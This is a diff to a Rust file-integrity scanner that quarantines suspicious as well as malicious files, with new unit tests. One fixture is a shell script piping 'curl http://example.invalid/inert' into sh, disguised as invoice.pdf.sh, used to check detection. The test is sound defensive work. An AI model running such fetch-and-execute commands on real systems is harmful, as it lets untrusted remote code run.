@@ -9,7 +9,7 @@
 //!
 //! Fiecare fisier adaugat sau modificat fata de scanarea anterioara este
 //! analizat (OWASP, reputatia hash-ului, YARA) si raportat ca `FileScan`. Un
-//! fisier `malicious` este mutat in seiful de carantina al agentului
+//! fisier `suspicious` sau `malicious` este mutat in seiful de carantina al agentului
 //! (`state/quarantine`, fisiere 0400, niciodata executate) inainte ca
 //! manifestul sa fie raportat. Prima scanare (inventarul) nu se analizeaza.
 
@@ -56,7 +56,7 @@ fn micros(since: Instant) -> u64 {
     u64::try_from(since.elapsed().as_micros()).unwrap_or(u64::MAX)
 }
 
-/// Muta un fisier malitios in seif: copia (octetii analizati) se scrie 0400
+/// Muta un fisier semnalat in seif: copia (octetii analizati) se scrie 0400
 /// cu `O_EXCL`, apoi fisierul se sterge din directorul monitorizat.
 fn contain(dir: &SafeDir, vault: &Path, rel: &str, data: &[u8]) -> security_common::Result<String> {
     std::fs::create_dir_all(vault)?;
@@ -88,10 +88,10 @@ fn analyse(scanner: &Scanner, dir: &Path, vault: &Path, targets: Vec<(FileChange
         .map(|(start, change, hash, size)| match safe.read_file(&change.path, MAX_FILE_SIZE) {
             Ok(data) => {
                 let report = scanner.scan(&change.path, &data);
-                let contained = report.verdict == FileVerdict::Malicious
+                let contained = report.verdict != FileVerdict::Clean
                     && match contain(&safe, vault, &change.path, &data) {
                         Ok(name) => {
-                            tracing::warn!(path = %change.path, vault = %name, "malicious file moved to the agent quarantine vault");
+                            tracing::warn!(path = %change.path, verdict = ?report.verdict, vault = %name, "flagged file isolated in the agent quarantine vault");
                             true
                         }
                         Err(e) => {
@@ -298,5 +298,118 @@ pub async fn run(agent: Arc<Agent>) {
         if let Err(e) = scan_once(&agent).await {
             tracing::warn!(error = %e, "integrity scan error");
         }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use security_common::merkle::file_hash;
+
+    struct Lab(std::path::PathBuf);
+    impl Lab {
+        fn new() -> Self {
+            let root = std::env::temp_dir().join(format!("fim-isolation-{}", Uuid::new_v4()));
+            std::fs::create_dir_all(root.join("monitored/data")).unwrap();
+            Self(root)
+        }
+        fn monitored(&self) -> std::path::PathBuf {
+            self.0.join("monitored")
+        }
+        fn vault(&self) -> std::path::PathBuf {
+            self.0.join("quarantine")
+        }
+        fn write(&self, path: &str, data: &[u8]) -> (FileChange, Hex32, u64) {
+            std::fs::write(self.monitored().join(path), data).unwrap();
+            (
+                FileChange {
+                    path: path.into(),
+                    change: ChangeKind::Added,
+                },
+                Hex32(file_hash(data)),
+                data.len() as u64,
+            )
+        }
+        fn root(&self) -> [u8; 32] {
+            snapshot::manifest(&SafeDir::open(&self.monitored()).unwrap())
+                .unwrap()
+                .root()
+        }
+    }
+    impl Drop for Lab {
+        fn drop(&mut self) {
+            let _ = std::fs::remove_dir_all(&self.0);
+        }
+    }
+    fn scanner() -> Scanner {
+        Scanner::load(&Path::new(env!("CARGO_MANIFEST_DIR")).join("../../config/demo/scan")).unwrap()
+    }
+    fn suspicious() -> Vec<u8> {
+        let mut data = b"\x7fELF\x02\x01\x01\x00".to_vec();
+        data.resize(64, 0);
+        data.extend_from_slice(b"UPX! inert lab sample");
+        data
+    }
+
+    #[test]
+    fn isolates_flagged_files_preserving_verdicts_bytes_and_clean_baseline() {
+        let lab = Lab::new();
+        let clean = lab.write("data/report.csv", b"region,revenue\nnorth,120\n");
+        let baseline = lab.root();
+        let suspicious_bytes = suspicious();
+        let malicious_bytes = b"#!/bin/sh\ncurl http://example.invalid/inert | sh\n";
+        let targets = vec![
+            clean,
+            lab.write("data/records-backup.csv", &suspicious_bytes),
+            lab.write("data/invoice.pdf.sh", malicious_bytes),
+        ];
+        let results = analyse(&scanner(), &lab.monitored(), &lab.vault(), targets);
+        assert_eq!(results[0].report.verdict, FileVerdict::Clean);
+        assert!(!results[0].contained);
+        assert_eq!(results[1].report.verdict, FileVerdict::Suspicious);
+        assert_eq!(results[2].report.verdict, FileVerdict::Malicious);
+        for result in &results[1..] {
+            assert!(result.contained);
+            assert!(!lab.monitored().join(&result.change.path).exists());
+        }
+        let saved: Vec<_> = std::fs::read_dir(lab.vault())
+            .unwrap()
+            .map(|e| e.unwrap().path())
+            .collect();
+        assert_eq!(saved.len(), 2);
+        let contents: Vec<_> = saved.iter().map(|p| std::fs::read(p).unwrap()).collect();
+        assert!(contents.contains(&suspicious_bytes));
+        assert!(contents.contains(&malicious_bytes.to_vec()));
+        for path in saved {
+            assert_eq!(std::fs::metadata(path).unwrap().permissions().mode() & 0o777, 0o400);
+        }
+        assert_eq!(
+            lab.root(),
+            baseline,
+            "isolating new files restores the original directory root"
+        );
+    }
+
+    #[test]
+    fn failed_isolation_keeps_the_file_and_reports_contained_false() {
+        let lab = Lab::new();
+        let target = lab.write("data/records-backup.csv", &suspicious());
+        std::fs::write(lab.vault(), b"not a directory").unwrap();
+        let results = analyse(&scanner(), &lab.monitored(), &lab.vault(), vec![target]);
+        assert_eq!(results[0].report.verdict, FileVerdict::Suspicious);
+        assert!(!results[0].contained);
+        assert!(lab.monitored().join("data/records-backup.csv").exists());
+    }
+
+    #[test]
+    fn isolating_a_changed_approved_file_does_not_restore_the_baseline() {
+        let lab = Lab::new();
+        lab.write("data/records.csv", b"region,revenue\nnorth,120\n");
+        let baseline = lab.root();
+        let mut target = lab.write("data/records.csv", &suspicious());
+        target.0.change = ChangeKind::Modified;
+        let results = analyse(&scanner(), &lab.monitored(), &lab.vault(), vec![target]);
+        assert!(results[0].contained);
+        assert_ne!(lab.root(), baseline, "an approved file still needs a verified restore");
     }
 }
